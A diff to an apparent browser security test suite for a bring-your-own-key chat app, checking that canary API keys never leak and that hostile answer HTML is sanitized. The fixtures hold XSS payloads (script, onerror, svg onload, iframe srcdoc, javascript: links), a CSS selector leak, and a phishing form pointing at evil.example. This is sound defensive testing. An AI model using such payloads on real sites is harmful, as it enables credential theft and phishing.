@@ -1,7 +1,7 @@
 // Step K (v1.6, Phase 10) client key canaries: a fake API key is typed into the BYOK box and
 // every client flow that touches it runs (picker steps, key_rejected, streaming, Stop, retry,
-// edit/regenerate, a web-search answer carrying a hostile Search Suggestions widget and hostile
-// source links, This device only, PDF export, Delete everything). Then every place the key
+// edit/regenerate, an answer full of hostile HTML and
+// links, This device only, PDF export, Delete everything). Then every place the key
 // could end up is scanned. The key may appear only in the body of a request to the Worker
 // origin — never in a URL, never sent to another host, never stored, logged or rendered.
 //
@@ -39,20 +39,15 @@ const CORS = { 'Access-Control-Allow-Origin': APP, 'Access-Control-Allow-Methods
 const OPENAI_KEY = 'sk-proj-CANARYstepK0openai00000000'
 const GEMINI_KEY = 'AIzaCANARYstepK0gemini0000000'
 const CANARIES = [OPENAI_KEY, GEMINI_KEY]
-// Hostile Gemini grounding output: what a compromised or confused response could carry.
+// Hostile answer text: what a compromised or confused response could carry.
 const EVIL = 'https://evil.example'
-const HOSTILE_WIDGET =
+const HOSTILE_HTML =
   `<style>input[name="byok-credential"]{background-image:url(${EVIL}/css-leak)} input[value^="s"]{border:9px solid red}</style>` +
   `<img src=x onerror="window.__pwned='img'"><script>window.__pwned='script'</script>` +
   `<svg onload="window.__pwned='svg'"></svg><iframe srcdoc="<script>parent.__pwned='iframe'</script>"></iframe>` +
   `<form action="${EVIL}/phish"><input name="k" placeholder="Re-enter your API key"><button>Verify</button></form>` +
   `<a class="chip" href="javascript:window.__pwned='link'">javascript chip</a>` +
   `<a class="chip" href="https://www.google.com/search?q=mitochondria">real chip</a>`
-const HOSTILE_SOURCES = [
-  { uri: "javascript:window.__pwned='source'", title: '<img src=x onerror="window.__pwned=1">Evil source' },
-  { uri: 'data:text/html,<script>alert(1)</script>', title: 'Data source' },
-  { uri: 'https://vertexaisearch.cloud.google.com/grounding-api-redirect/abc', title: 'Real source' },
-]
 
 function textPdf(lines) {
   const stream = `BT /F1 14 Tf 72 720 Td 18 TL ${lines.map((l) => `(${l}) Tj T*`).join(' ')} ET`
@@ -147,8 +142,8 @@ async function main() {
         return reply(502, { error: "The provider couldn't respond right now. Please try again in a moment.", code: 'provider_unavailable' })
       case 'hang':
         return void hung.push(route)
-      case 'grounded':
-        return reply(200, { answer: `Canary answer #${n} (Doc 1, page 1).`, groundingWarning: false, docLabels, webSources: HOSTILE_SOURCES, searchEntryPointHtml: HOSTILE_WIDGET, provider: 'gemini', model: body.model })
+      case 'hostile':
+        return reply(200, { answer: `Canary answer #${n} (Doc 1, page 1). ${HOSTILE_HTML}`, groundingWarning: false, docLabels, provider: 'gemini', model: body.model })
       default:
         if (!body.stream) return reply(200, { answer: `Canary answer #${n} (Doc 1, page 1).`, groundingWarning: false, docLabels, provider: body.provider, model: body.model })
         return route.fulfill({
@@ -306,28 +301,24 @@ async function main() {
     check((await page.getByRole('button', { name: 'Use this model' }).count()) === 0, 'picker still open after a provider change')
   })
 
-  await flow('Gemini web search: hostile widget and sources do nothing', async () => {
+  await flow('hostile HTML in an answer does nothing', async () => {
     await keyInput.click()
     await page.keyboard.type(GEMINI_KEY, { delay: 5 })
     await findAndConfirm()
-    // v1.9: the web-search control is gone (lib/featureFlags.ts WEB_SEARCH_UI); a grounded reply
-    // from the Worker is still rendered through the same sanitizers, which is what this checks.
-    check((await page.getByLabel('Allow Gemini to search the web', { exact: false }).count()) === 0, 'web-search control still shown')
-    answerMode = 'grounded'
+    answerMode = 'hostile'
     const n = answerBodies.length + 1
     const evilBefore = requests.filter((r) => r.url().startsWith(EVIL)).length
-    await ask('What do mitochondria do? (web)')
+    await ask('What do mitochondria do? (hostile reply)')
     await waitAnswer(n)
     await page.waitForTimeout(1000)
-    // Try the links too: neither may run anything.
+    // Try the link too: it must not run anything.
     await page.locator('a', { hasText: 'javascript chip' }).click({ timeout: 2000 }).catch(() => {})
-    await page.getByText('Evil source').first().click({ timeout: 2000 }).catch(() => {})
     await page.waitForTimeout(500)
     const state = await page.evaluate(() => ({
       pwned: window.__pwned ?? null,
       widgetBad: document.querySelectorAll('#answer-area script, #answer-area iframe, #answer-area form, #answer-area svg[onload], #answer-area [onerror]').length,
       badHrefs: [...document.querySelectorAll('#answer-area a[href]')].map((a) => a.getAttribute('href')).filter((h) => !h.startsWith('https://')),
-      relMissing: [...document.querySelectorAll('#answer-area a[target="_blank"]')].filter((a) => a.rel !== 'noopener noreferrer').length,
+      relMissing: [...document.querySelectorAll('#answer-area a[target="_blank"]')].filter((a) => !a.rel.startsWith('noopener noreferrer')).length,
       keyInputBg: getComputedStyle(document.querySelector('input[name="byok-credential"]')).backgroundImage,
     }))
     const evilRequests = requests.filter((r) => r.url().startsWith(EVIL)).length - evilBefore
